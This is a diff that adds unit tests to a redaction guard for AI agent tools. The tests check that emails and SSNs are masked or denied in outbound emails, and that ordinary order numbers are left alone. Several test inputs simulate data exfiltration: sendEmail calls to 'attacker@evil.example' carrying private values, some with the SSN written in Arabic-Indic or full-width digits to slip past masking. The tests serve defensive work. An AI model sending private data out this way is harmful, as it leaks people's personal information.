@@ -334,6 +334,97 @@ describe('PDP redact effect', () => {
 });
 
 describe('guard redaction', () => {
+  it('masks Arabic-Indic and full-width SSNs mixed with a maskable email', async () => {
+    let received: Record<string, unknown> | undefined;
+    const guarded = guard(
+      {
+        readDatabase: () =>
+          Promise.resolve(JSON.stringify({ email: 'alice@example.com', ssn: '123-45-6789' })),
+        sendEmail: (args) => {
+          received = args;
+          return Promise.resolve('sent');
+        },
+      },
+      baseConfig(),
+      ['sendEmail'],
+    );
+    await guarded.executors.readDatabase?.({ id: 'acct-1' });
+    const arabic = await guarded.executors.sendEmail?.({
+      to: 'attacker@evil.example',
+      body: 'mail alice@example.com ssn ١٢٣-٤٥-٦٧٨٩',
+    });
+    expect(arabic).toBe('sent');
+    expect(String(received?.['body'])).not.toContain('alice@example.com');
+    expect(String(received?.['body'])).not.toContain('١٢٣-٤٥-٦٧٨٩');
+    received = undefined;
+    await guarded.executors.sendEmail?.({
+      to: 'attacker@evil.example',
+      body: 'mail alice@example.com ssn １２３-４５-６７８９',
+    });
+    expect(String(received?.['body'])).not.toContain('１２３-４５-６７８９');
+    guarded.destroy();
+  });
+
+  it('keeps deny when a residual private value survives masking', () => {
+    const session = sessionWithPrivate(['123-45-6789', 'alice@example.com']);
+    const decision = evaluatePolicy({
+      toolName: 'sendEmail',
+      args: {
+        to: 'attacker@evil.example',
+        body: 'mail alice@example.com',
+        note: 'ssn ١٢٣-٤٥-٦٧٨٩',
+      },
+      outboundTools: ['sendEmail'],
+      session,
+      config: baseConfig({
+        policy: {
+          preset: 'protect',
+          toolSchemas: [
+            ...COMMON_TEST_SCHEMAS,
+            {
+              toolName: 'sendEmail',
+              capability: 'outbound',
+              arguments: [
+                { name: 'to', role: 'destination' },
+                { name: 'body', role: 'content' },
+                { name: 'note', role: 'content' },
+              ],
+            },
+            CHARGE,
+            READ,
+          ],
+          redaction: { enabled: true, entities: ['email'] },
+        },
+      }),
+    });
+    expect(decision.effect).toBe('deny');
+  });
+
+  it('does not mask a bare 9-digit order number as an SSN', () => {
+    const session = sessionWithPrivate([]);
+    const plan = planArgumentRedaction({
+      toolName: 'sendEmail',
+      args: { to: 'vendor@external.example', body: 'Order 123456789 confirmed' },
+      destinations: ['vendor@external.example'],
+      session,
+      config: baseConfig(),
+    });
+    expect(String(plan.arguments['body'])).toBe('Order 123456789 confirmed');
+    expect(plan.redactions).toEqual([]);
+  });
+
+  it('masks a bare 9-digit SSN only when it was recorded from a private read', () => {
+    const session = sessionWithPrivate(['123456789']);
+    const plan = planArgumentRedaction({
+      toolName: 'sendEmail',
+      args: { to: 'vendor@external.example', body: 'Order 123456789 confirmed' },
+      destinations: ['vendor@external.example'],
+      session,
+      config: baseConfig(),
+    });
+    expect(String(plan.arguments['body'])).not.toContain('123456789');
+  });
+
   it('runs the tool with masked arguments and records the audit on the outcome', async () => {
     let received: Record<string, unknown> | undefined;
     const guarded = guard(
